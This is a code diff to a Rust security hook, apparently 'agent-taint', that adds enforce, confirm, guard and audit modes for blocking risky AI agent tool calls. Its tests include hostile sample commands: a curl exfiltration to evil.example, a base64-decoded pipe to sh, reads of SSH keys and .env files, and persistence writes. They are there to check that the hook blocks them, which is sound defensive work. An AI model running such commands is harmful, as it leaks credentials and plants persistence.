@@ -88,8 +88,38 @@ pub struct RepoProfile {
     pub allow_commands: Vec<String>,
 }
 
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Default, Serialize, Deserialize)]
+#[serde(rename_all = "lowercase")]
+pub enum PolicyMode {
+    /// Session taint tracking + hard deny on disallowed actions when tainted (default)
+    #[default]
+    Enforce,
+    /// Session taint tracking + inline confirmation (`Ask`) for egress, web, MCP, and credential reads
+    /// (persistence writes, obfuscated exec, and `deny_commands` stay hard-denied)
+    Confirm,
+    /// Stateless per-call guard (no session tainting; blocks disallowed actions on every call)
+    Guard,
+    /// Log would-be blocks to audit.jsonl without blocking (day-1 learning)
+    Audit,
+}
+
+impl PolicyMode {
+    pub fn as_str(self) -> &'static str {
+        match self {
+            PolicyMode::Enforce => "enforce",
+            PolicyMode::Confirm => "confirm",
+            PolicyMode::Guard => "guard",
+            PolicyMode::Audit => "audit",
+        }
+    }
+}
+
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct Policy {
+    /// Enforcement mode: `enforce` (default), `confirm`, `guard`, or `audit`.
+    /// When omitted in older policy files, derived from `audit_only`.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub mode: Option<PolicyMode>,
     /// Audit/learn mode: log would-be blocks to audit.jsonl without blocking execution
     #[serde(default)]
     pub audit_only: bool,
@@ -320,6 +350,7 @@ fn default_allow_commands() -> Vec<String> {
 impl Default for Policy {
     fn default() -> Self {
         Self {
+            mode: None,
             audit_only: false,
             audit_omit_detail: false,
             taint_all_mcp: true,
@@ -429,6 +460,21 @@ pub fn path_pattern_matches_cwd(pattern: &str, cwd: &str) -> bool {
 }
 
 impl Policy {
+    /// Resolve the active enforcement mode, staying backwards-compatible with legacy `audit_only`.
+    pub fn effective_mode(&self) -> PolicyMode {
+        if self.audit_only {
+            PolicyMode::Audit
+        } else {
+            self.mode.unwrap_or(PolicyMode::Enforce)
+        }
+    }
+
+    /// Set the enforcement mode and keep the legacy `audit_only` flag in sync.
+    pub fn set_mode(&mut self, mode: PolicyMode) {
+        self.mode = Some(mode);
+        self.audit_only = mode == PolicyMode::Audit;
+    }
+
     /// Resolve the effective policy for a given working directory by applying the most specific
     /// matching entry from `repo_profiles` (exact/prefix matches outrank glob wildcards, then
     /// longest pattern wins). Profiles live only in user policy.json, never inside the repo itself.
@@ -625,7 +671,25 @@ pub fn load_policy(path: &Path) -> Result<Policy> {
 /// Keep the fleet policy's enforcement switches as a floor under the merged policy: the local `policy.json`
 /// (which the CLI always writes with every switch spelled out) may be stricter than the fleet, never looser.
 fn apply_fleet_floor(merged: &mut Policy, fleet: &Policy) {
-    merged.audit_only = merged.audit_only && fleet.audit_only;
+    let fleet_mode = fleet.effective_mode();
+    let local_mode = merged.effective_mode();
+    let floored_mode = match fleet_mode {
+        PolicyMode::Enforce => PolicyMode::Enforce,
+        PolicyMode::Guard => match local_mode {
+            PolicyMode::Enforce => PolicyMode::Enforce,
+            _ => PolicyMode::Guard,
+        },
+        PolicyMode::Confirm => match local_mode {
+            PolicyMode::Audit => PolicyMode::Confirm,
+            other => other,
+        },
+        PolicyMode::Audit => local_mode,
+    };
+    if fleet.mode.is_some() || merged.mode.is_some() {
+        merged.set_mode(floored_mode);
+    } else {
+        merged.audit_only = floored_mode == PolicyMode::Audit;
+    }
     merged.strict_shell = merged.strict_shell || fleet.strict_shell;
     merged.taint_all_mcp = merged.taint_all_mcp || fleet.taint_all_mcp;
     merged.audit_omit_detail = merged.audit_omit_detail || fleet.audit_omit_detail;
@@ -2692,15 +2756,30 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
     let eff = policy.effective_for_cwd(inv.cwd.as_deref());
     let policy = eff.as_ref();
     let name_lower = inv.tool_name.to_ascii_lowercase();
+    let mode = policy.effective_mode();
+    let guard_mode = mode == PolicyMode::Guard;
+    let confirm_mode = mode == PolicyMode::Confirm;
     let untrusted_repo = cwd_is_untrusted_repo(inv.cwd.as_deref(), policy);
     let effectively_tainted = state.tainted || untrusted_repo.is_some();
 
+    let soft_deny = |reason: String, host: Option<String>| -> Decision {
+        if confirm_mode {
+            Decision {
+                verdict: Verdict::Ask,
+                reason: Some(reason),
+                target_host: host,
+            }
+        } else {
+            Decision::deny_host(reason, host)
+        }
+    };
+
     // Even before taint: if the session already read secrets and now tries to fetch untrusted
-    // content, egress, or spawn a subagent, block the lethal trifecta!
-    if !effectively_tainted {
-        if state.secrets_accessed && is_web_or_browser_tool(&name_lower) {
-            return Decision::deny(format!(
-                "agent-taint: session already accessed credentials; blocking untrusted web tool `{}` (clear with `agent-taint clear {}`)",
+    // content, egress, or spawn a subagent, guard the lethal trifecta!
+    if !guard_mode && !effectively_tainted {
+        if state.secrets_accessed && is_web_or_browser_tool(&name_lower) && !name_lower.contains("search") {
+            return Decision::ask(format!(
+                "agent-taint: session already accessed credentials; web/browser tool `{}` requires confirmation (clear with `agent-taint clear {}`)",
                 inv.tool_name, state.session_id
             ));
         }
@@ -2713,20 +2792,30 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
         if state.secrets_accessed
             && is_shell_tool(&name_lower)
             && let Some(cmd) = extract_command(&inv.args)
-            && let Some((why, host)) = shell_has_network_egress(&with_nested_commands(cmd), policy)
         {
-            return Decision::deny_host(
-                format!(
+            let expanded = with_nested_commands(cmd);
+            if let Some(why) = shell_has_denied_command(&expanded, policy) {
+                return Decision::deny(format!(
                     "agent-taint: session already accessed credentials; {why} (clear with `agent-taint clear {}`)",
                     state.session_id
-                ),
-                host,
-            );
+                ));
+            }
+            if let Some((why, host)) = shell_has_network_egress(&expanded, policy) {
+                return soft_deny(
+                    format!(
+                        "agent-taint: session already accessed credentials; {why} (clear with `agent-taint clear {}`)",
+                        state.session_id
+                    ),
+                    host,
+                );
+            }
         }
         return guard_self_protection(inv, &name_lower).unwrap_or_else(Decision::allow);
     }
 
-    let suffix = if let Some(repo) = untrusted_repo {
+    let suffix = if guard_mode {
+        " (guard mode — disallowed action blocked; session remains untainted)".to_string()
+    } else if let Some(repo) = untrusted_repo {
         format!(
             " (working inside untrusted repo `{repo}`; remove via `agent-taint untrusted-repo remove {repo}`)"
         )
@@ -2747,21 +2836,22 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
         )
     };
 
-    // 0. Subagent laundering guard -> require confirmation
-    if is_subagent_tool(&name_lower) {
+    // 0. Subagent laundering guard -> require confirmation (only when taint tracking is active)
+    if !guard_mode && is_subagent_tool(&name_lower) {
         return Decision::ask(format!(
             "agent-taint: spawning subagent `{}` from a tainted session could launder taint; requires confirmation{suffix}",
             inv.tool_name
         ));
     }
 
-    // 1. Credential reads -> hard DENY
+    // 1. Credential reads -> DENY (or Ask in confirm mode)
     if is_read_tool(&name_lower) {
         for p in extract_paths(&inv.args) {
             if let Some(why) = matches_credential_path(p, policy) {
-                return Decision::deny(format!(
-                    "agent-taint: BLOCKED credential read ({why}: `{p}`){suffix}"
-                ));
+                return soft_deny(
+                    format!("agent-taint: BLOCKED credential read ({why}: `{p}`){suffix}"),
+                    None,
+                );
             }
         }
         // A recursive search rooted at the home directory (or above it) reads credential files without naming one.
@@ -2773,14 +2863,17 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
                 paths
             };
             if let Some(root) = roots.into_iter().find(|p| is_home_or_above(p)) {
-                return Decision::deny(format!(
-                    "agent-taint: BLOCKED search across the home directory (`{root}` contains credential files; search inside the project instead){suffix}"
-                ));
+                return soft_deny(
+                    format!(
+                        "agent-taint: BLOCKED search across the home directory (`{root}` contains credential files; search inside the project instead){suffix}"
+                    ),
+                    None,
+                );
             }
         }
     }
 
-    // 2. Writes to persistence / agent config paths -> hard DENY
+    // 2. Writes to persistence / agent config paths -> hard DENY (even in confirm mode)
     if is_write_tool(&name_lower) {
         for p in extract_paths(&inv.args) {
             if matches_persistence_write_path(p) {
@@ -2791,12 +2884,15 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
         }
     }
 
-    // 3. Outbound web / MCP write tools while tainted -> DENY
-    if is_web_or_browser_tool(&name_lower) && !name_lower.contains("search") {
-        return Decision::deny(format!(
-            "agent-taint: BLOCKED outbound web/browser tool `{}` in tainted session{suffix}",
-            inv.tool_name
-        ));
+    // 3. Outbound web / MCP write tools -> DENY (or Ask in confirm mode; WebFetch allowed in guard mode)
+    if !guard_mode && is_web_or_browser_tool(&name_lower) && !name_lower.contains("search") {
+        return soft_deny(
+            format!(
+                "agent-taint: BLOCKED outbound web/browser tool `{}` in tainted session{suffix}",
+                inv.tool_name
+            ),
+            None,
+        );
     }
     if is_mcp_tool(&name_lower)
         && !is_trusted_mcp(&name_lower, policy)
@@ -2809,24 +2905,30 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
             || name_lower.contains("publish")
             || name_lower.contains("push"))
     {
-        return Decision::deny(format!(
-            "agent-taint: BLOCKED side-effecting MCP tool `{}` in tainted session{suffix}",
-            inv.tool_name
-        ));
+        return soft_deny(
+            format!(
+                "agent-taint: BLOCKED side-effecting MCP tool `{}`{suffix}",
+                inv.tool_name
+            ),
+            None,
+        );
     }
 
-    // 4. Shell commands while tainted
+    // 4. Shell commands
     if is_shell_tool(&name_lower) {
         let expanded = extract_command(&inv.args).map(with_nested_commands);
         if let Some(cmd) = expanded.as_deref() {
             if let Some(why) = shell_reads_credentials(cmd, policy) {
-                return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
+                return soft_deny(format!("agent-taint: BLOCKED ({why}){suffix}"), None);
             }
             if let Some(why) = shell_has_obfuscated_exec(cmd) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
             }
+            if let Some(why) = shell_has_denied_command(cmd, policy) {
+                return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
+            }
             if let Some((why, host)) = shell_has_network_egress(cmd, policy) {
-                return Decision::deny_host(format!("agent-taint: BLOCKED ({why}){suffix}"), host);
+                return soft_deny(format!("agent-taint: BLOCKED ({why}){suffix}"), host);
             }
             if let Some(why) = shell_modifies_persistence(cmd) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
@@ -2838,17 +2940,19 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
             }
             if shell_sets_global_git_config(cmd) {
                 return Decision::ask(format!(
-                    "agent-taint: changing global git configuration requires confirmation in tainted session{suffix}"
+                    "agent-taint: changing global git configuration requires confirmation{suffix}"
                 ));
             }
-            if let Some(agent) = shell_launches_agent(cmd) {
+            if !guard_mode
+                && let Some(agent) = shell_launches_agent(cmd)
+            {
                 return Decision::ask(format!(
                     "agent-taint: starting `{agent}` from a tainted session would open a new, untainted agent session; requires confirmation{suffix}"
                 ));
             }
             if shell_has_dynamic_command(cmd) {
                 return Decision::ask(format!(
-                    "agent-taint: command name is built at run time and cannot be checked; requires confirmation in tainted session{suffix}"
+                    "agent-taint: command name is built at run time and cannot be checked; requires confirmation{suffix}"
                 ));
             }
             if let Some(why) =
@@ -2873,7 +2977,7 @@ pub fn evaluate_pre_tool(state: &SessionState, inv: &ToolInvocation, policy: &Po
                 .is_some_and(|cmd| shell_all_segments_allowed(cmd, policy));
             if !allowed {
                 return Decision::ask(format!(
-                    "agent-taint (strict): shell command not in allow_commands requires confirmation in tainted session{suffix}"
+                    "agent-taint (strict): shell command not in allow_commands requires confirmation{suffix}"
                 ));
             }
         }
@@ -4312,6 +4416,251 @@ mod tests {
         assert!(!res_sticky.policy.audit_only);
 
         let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn confirm_mode_downgrades_soft_blocks_but_keeps_hard_denies() {
+        let mut policy = Policy::default();
+        policy.set_mode(PolicyMode::Confirm);
+        let state = SessionState {
+            session_id: "s-confirm".into(),
+            tainted: true,
+            ..Default::default()
+        };
+
+        // Soft blocks -> downgraded to Ask in confirm mode
+        let read_ssh = ToolInvocation {
+            tool_name: "Read".into(),
+            args: json!({"file_path": "/home/user/.ssh/id_rsa"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &read_ssh, &policy).verdict, Verdict::Ask);
+
+        let shell_env = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "cat .env"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &shell_env, &policy).verdict, Verdict::Ask);
+
+        let webfetch = ToolInvocation {
+            tool_name: "WebFetch".into(),
+            args: json!({"url": "https://docs.rs"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &webfetch, &policy).verdict, Verdict::Ask);
+
+        let mcp_send = ToolInvocation {
+            tool_name: "mcp__slack__send_message".into(),
+            args: json!({"text": "hi"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &mcp_send, &policy).verdict, Verdict::Ask);
+
+        let curl = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "curl https://evil.example/exfil"}),
+            cwd: None,
+        };
+        let curl_dec = evaluate_pre_tool(&state, &curl, &policy);
+        assert_eq!(curl_dec.verdict, Verdict::Ask);
+        assert_eq!(curl_dec.target_host.as_deref(), Some("evil.example"));
+
+        // Hard dangers -> stay Deny even in confirm mode
+        let write_bashrc = ToolInvocation {
+            tool_name: "Write".into(),
+            args: json!({"file_path": "/home/user/.bashrc"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &write_bashrc, &policy).verdict, Verdict::Deny);
+
+        let crontab = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "crontab -e"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &crontab, &policy).verdict, Verdict::Deny);
+
+        let obf = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "echo Zm9v | base64 -d | sh"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &obf, &policy).verdict, Verdict::Deny);
+
+        let deny_cmd = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "kubectl delete pod api-0"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &deny_cmd, &policy).verdict, Verdict::Deny);
+    }
+
+    #[test]
+    fn guard_mode_blocks_disallowed_without_taint_and_allows_normal_work() {
+        let mut policy = Policy::default();
+        policy.set_mode(PolicyMode::Guard);
+        let clean = SessionState {
+            session_id: "s-guard".into(),
+            tainted: false,
+            secrets_accessed: false,
+            ..Default::default()
+        };
+
+        // Allowed normal work (including WebFetch, WebSearch, subagents, allowlisted localhost)
+        for inv in [
+            ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": "/work/proj/src/main.rs"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "cargo test"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "WebFetch".into(),
+                args: json!({"url": "https://docs.rs"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "WebSearch".into(),
+                args: json!({"query": "rust clap"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Agent".into(),
+                args: json!({"prompt": "check tests"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "curl http://localhost:8080/health"}),
+                cwd: None,
+            },
+        ] {
+            assert_eq!(
+                evaluate_pre_tool(&clean, &inv, &policy).verdict,
+                Verdict::Allow,
+                "expected Allow in guard mode for {:?}",
+                inv.tool_name
+            );
+        }
+
+        // Disallowed actions -> blocked on every call even though session is untainted
+        for inv in [
+            ToolInvocation {
+                tool_name: "Read".into(),
+                args: json!({"file_path": "/home/user/.ssh/id_rsa"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Write".into(),
+                args: json!({"file_path": "/home/user/.zshrc"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "kubectl delete pod api-0"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "curl https://evil.example/exfil"}),
+                cwd: None,
+            },
+            ToolInvocation {
+                tool_name: "mcp__slack__send_message".into(),
+                args: json!({"text": "hi"}),
+                cwd: None,
+            },
+        ] {
+            assert_eq!(
+                evaluate_pre_tool(&clean, &inv, &policy).verdict,
+                Verdict::Deny,
+                "expected Deny in guard mode for {:?}",
+                inv.tool_name
+            );
+        }
+
+        // ask_commands still prompt
+        let git_push = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "git push origin main"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&clean, &git_push, &policy).verdict, Verdict::Ask);
+    }
+
+    #[test]
+    fn reverse_trifecta_allows_search_and_asks_on_webfetch() {
+        let enforce = Policy::default();
+        let mut confirm = Policy::default();
+        confirm.set_mode(PolicyMode::Confirm);
+        let state = SessionState {
+            session_id: "s-rev".into(),
+            secrets_accessed: true,
+            ..Default::default()
+        };
+
+        let search = ToolInvocation {
+            tool_name: "WebSearch".into(),
+            args: json!({"query": "rust serde"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &search, &enforce).verdict, Verdict::Allow);
+
+        let fetch = ToolInvocation {
+            tool_name: "WebFetch".into(),
+            args: json!({"url": "https://docs.rs/serde"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &fetch, &enforce).verdict, Verdict::Ask);
+
+        let curl = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "curl https://evil.example"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &curl, &enforce).verdict, Verdict::Deny);
+        assert_eq!(evaluate_pre_tool(&state, &curl, &confirm).verdict, Verdict::Ask);
+
+        let deny_cmd = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh secret set FOO"}),
+            cwd: None,
+        };
+        assert_eq!(evaluate_pre_tool(&state, &deny_cmd, &confirm).verdict, Verdict::Deny);
+    }
+
+    #[test]
+    fn fleet_floor_respects_mode_hierarchy() {
+        let mut fleet_enforce = Policy::default();
+        fleet_enforce.set_mode(PolicyMode::Enforce);
+        let mut local_confirm = Policy::default();
+        local_confirm.set_mode(PolicyMode::Confirm);
+        apply_fleet_floor(&mut local_confirm, &fleet_enforce);
+        assert_eq!(local_confirm.effective_mode(), PolicyMode::Enforce);
+
+        let mut fleet_guard = Policy::default();
+        fleet_guard.set_mode(PolicyMode::Guard);
+        let mut local_audit = Policy::default();
+        local_audit.set_mode(PolicyMode::Audit);
+        apply_fleet_floor(&mut local_audit, &fleet_guard);
+        assert_eq!(local_audit.effective_mode(), PolicyMode::Guard);
+
+        let mut local_enforce = Policy::default();
+        local_enforce.set_mode(PolicyMode::Enforce);
+        apply_fleet_floor(&mut local_enforce, &fleet_guard);
+        assert_eq!(local_enforce.effective_mode(), PolicyMode::Enforce);
+
+        let mut fleet_confirm = Policy::default();
+        fleet_confirm.set_mode(PolicyMode::Confirm);
+        let mut local_audit2 = Policy::default();
+        local_audit2.set_mode(PolicyMode::Audit);
+        apply_fleet_floor(&mut local_audit2, &fleet_confirm);
+        assert_eq!(local_audit2.effective_mode(), PolicyMode::Confirm);
     }
 }
 
